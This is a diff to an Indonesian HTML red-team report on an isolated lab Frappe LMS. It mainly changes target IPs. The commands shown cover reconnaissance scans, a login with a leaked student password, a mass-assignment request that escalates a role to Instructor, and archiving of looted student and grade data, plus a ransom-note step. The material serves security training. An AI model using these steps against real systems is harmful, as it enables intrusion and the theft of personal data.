@@ -42,7 +42,7 @@
       <p>Dokumentasi kronologis murni dari perspektif penyerang (tanpa tampilan SIEM) mengikuti 7 fase <strong>Cyber Kill Chain</strong>. Seluruh 21 langkah telah diselaraskan penuh dengan rantai kerentanan aplikasi (<code>get_lms_settings</code> &rarr; BAC <code>update_profile_settings</code> &rarr; SSTI Laporan PDF) serta 25 tangkapan layar eksekusi asli.</p>
     </header>
 
-    <div class="callout warn"><strong>Batas Etika &amp; Sinkronisasi Lab:</strong> Seluruh pengujian dijalankan di dalam jaringan lab terisolasi dengan data mahasiswa sintetis. Alamat target pada bukti tangkapan layar (<code>192.168.43.159</code> / <code>10.10.206.21</code> pada interface lab maupun <code>10.10.0.10</code> pada jaringan Host-Only OVA) merujuk pada layanan WAF + Frappe <code>LMS-VM</code> yang sama.</div>
+    <div class="callout warn"><strong>Batas Etika &amp; Sinkronisasi Lab:</strong> Seluruh pengujian dijalankan di dalam jaringan lab terisolasi dengan data mahasiswa sintetis. Alamat target pada bukti tangkapan layar (<code>10.10.206.21</code> / <code>10.10.206.21</code> pada interface lab maupun <code>10.10.0.10</code> pada jaringan Host-Only OVA) merujuk pada layanan WAF + Frappe <code>LMS-VM</code> yang sama.</div>
 
     <section id="rt-phase-01">
       <div class="sec-head"><span class="sec-num">01</span><h2>Fase 1 — Reconnaissance &amp; Information Disclosure (Langkah 01–06)</h2></div>
@@ -56,7 +56,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 01 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>nmap -sV -sC 192.168.43.159</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 01 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>nmap -sV -sC 10.10.206.21</code></pre></div>
           <figure class="shot"><img src="assets/results/s01-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 01 - Port Scanning (Nmap)"><figcaption><strong>Bukti Eksekusi Langkah 01 (1/1):</strong> Port Scanning (Nmap).</figcaption></figure>
         </div>
       </div>      <div class="step">
@@ -68,7 +68,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 02 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>whatweb -v http://192.168.43.159</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 02 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>whatweb -v http://10.10.206.21</code></pre></div>
           <figure class="shot"><img src="assets/results/s02-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 02 - Technology Fingerprinting (WhatWeb)"><figcaption><strong>Bukti Eksekusi Langkah 02 (1/1):</strong> Technology Fingerprinting (WhatWeb).</figcaption></figure>
         </div>
       </div>      <div class="step">
@@ -80,7 +80,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 03 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>nikto -h http://192.168.43.159</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 03 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>nikto -h http://10.10.206.21</code></pre></div>
           <figure class="shot"><img src="assets/results/s03-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 03 - Web Vulnerability Scanning (Nikto)"><figcaption><strong>Bukti Eksekusi Langkah 03 (1/1):</strong> Web Vulnerability Scanning (Nikto).</figcaption></figure>
         </div>
       </div>      <div class="step">
@@ -92,7 +92,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 04 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>gobuster dir -u http://192.168.43.159 -w /usr/share/wordlists/dirb/common.txt</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 04 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>gobuster dir -u http://10.10.206.21 -w /usr/share/wordlists/dirb/common.txt</code></pre></div>
           <figure class="shot"><img src="assets/results/s04-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 04 - Directory Brute-Force (Gobuster)"><figcaption><strong>Bukti Eksekusi Langkah 04 (1/1):</strong> Directory Brute-Force (Gobuster).</figcaption></figure>
         </div>
       </div>      <div class="step">
@@ -104,7 +104,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 05 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>ffuf -u http://192.168.43.159/api/method/lms.lms.api.FUZZ -w lms_methods.txt</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 05 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>ffuf -u http://10.10.206.21/api/method/lms.lms.api.FUZZ -w lms_methods.txt</code></pre></div>
           <figure class="shot"><img src="assets/results/s05-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 05 - API Endpoint Enumeration (ffuf)"><figcaption><strong>Bukti Eksekusi Langkah 05 (1/1):</strong> API Endpoint Enumeration (ffuf).</figcaption></figure>
         </div>
       </div>      <div class="step">
@@ -116,7 +116,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 06 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>curl -s http://192.168.43.159/api/method/lms.lms.api.get_lms_settings</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 06 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>curl -s http://10.10.206.21/api/method/lms.lms.api.get_lms_settings</code></pre></div>
           <figure class="shot"><img src="assets/results/s06-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 06 - Information Disclosure (Kebocoran Endpoint API LMS)"><figcaption><strong>Bukti Eksekusi Langkah 06 (1/1):</strong> Information Disclosure (Kebocoran Endpoint API LMS).</figcaption></figure>
         </div>
       </div>
@@ -132,7 +132,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 07 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>POST http://192.168.43.159/api/method/login (adi.munawir231027@student... / Mahasiswa123!)</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 07 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>POST http://10.10.206.21/api/method/login (adi.fajarwati220696@student.univ-xyz.ac.id / Mahasiswa123!)</code></pre></div>
           <div class="rule-grid"><figure class="shot"><img src="assets/results/s07-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 07 - Initial Access - Login Akun Mahasiswa (Kredensial Bocor)"><figcaption><strong>Bukti Eksekusi Langkah 07 (1/2):</strong> Initial Access - Login Akun Mahasiswa (Kredensial Bocor).</figcaption></figure><figure class="shot"><img src="assets/results/s07-attack-2.png" loading="lazy" alt="Bukti Eksekusi Langkah 07 - Initial Access - Login Akun Mahasiswa (Kredensial Bocor)"><figcaption><strong>Bukti Eksekusi Langkah 07 (2/2):</strong> Initial Access - Login Akun Mahasiswa (Kredensial Bocor).</figcaption></figure></div>
         </div>
       </div>
@@ -148,7 +148,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 08 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>fetch(&quot;http://192.168.43.159/api/method/lms.lms.api.update_profile_settings&quot;, {method:&quot;POST&quot;, body:&#x27;{&quot;settings&quot;:&quot;{\&quot;roles\&quot;:[\&quot;Instructor\&quot;]}&quot;}&#x27;})</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 08 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>fetch(&quot;http://10.10.206.21/api/method/lms.lms.api.update_profile_settings&quot;, {method:&quot;POST&quot;, body:&#x27;{&quot;settings&quot;:&quot;{\&quot;roles\&quot;:[\&quot;Instructor\&quot;]}&quot;}&#x27;})</code></pre></div>
           <div class="rule-grid"><figure class="shot"><img src="assets/results/s08-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 08 - Broken Access Control / BAC (Mass Assignment &amp; Role Escalation)"><figcaption><strong>Bukti Eksekusi Langkah 08 (1/2):</strong> Broken Access Control / BAC (Mass Assignment &amp; Role Escalation).</figcaption></figure><figure class="shot"><img src="assets/results/s08-attack-2.png" loading="lazy" alt="Bukti Eksekusi Langkah 08 - Broken Access Control / BAC (Mass Assignment &amp; Role Escalation)"><figcaption><strong>Bukti Eksekusi Langkah 08 (2/2):</strong> Broken Access Control / BAC (Mass Assignment &amp; Role Escalation).</figcaption></figure></div>
         </div>
       </div>
@@ -260,7 +260,7 @@
           </div>
         </div>
         <div class="step-body">
-          <div class="codeblock"><div class="code-top"><span>Langkah 16 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv</code></pre></div>
+          <div class="codeblock"><div class="code-top"><span>Langkah 16 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv loot_dosen.csv</code></pre></div>
           <figure class="shot"><img src="assets/results/s16-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 16 - Data Staging &amp; Archiving di /tmp"><figcaption><strong>Bukti Eksekusi Langkah 16 (1/1):</strong> Data Staging &amp; Archiving di /tmp.</figcaption></figure>
         </div>
       </div>      <div class="step">
@@ -304,7 +304,7 @@
           <input class="step-check" type="checkbox" data-step="rt20">
           <div>
             <div class="step-title">Langkah 20 &mdash; Pembuatan Ransom Note (RANSOM_NOTE.txt)</div>
-            <div class="step-sub">Meninggalkan pesan tebusan ransomware di server target</div>
+            <div class="step-sub">Meninggalkan pesan tebusan RANSOM_NOTE.txt pada direktori situs lms.localhost / /tmp</div>
           </div>
         </div>
         <div class="step-body">
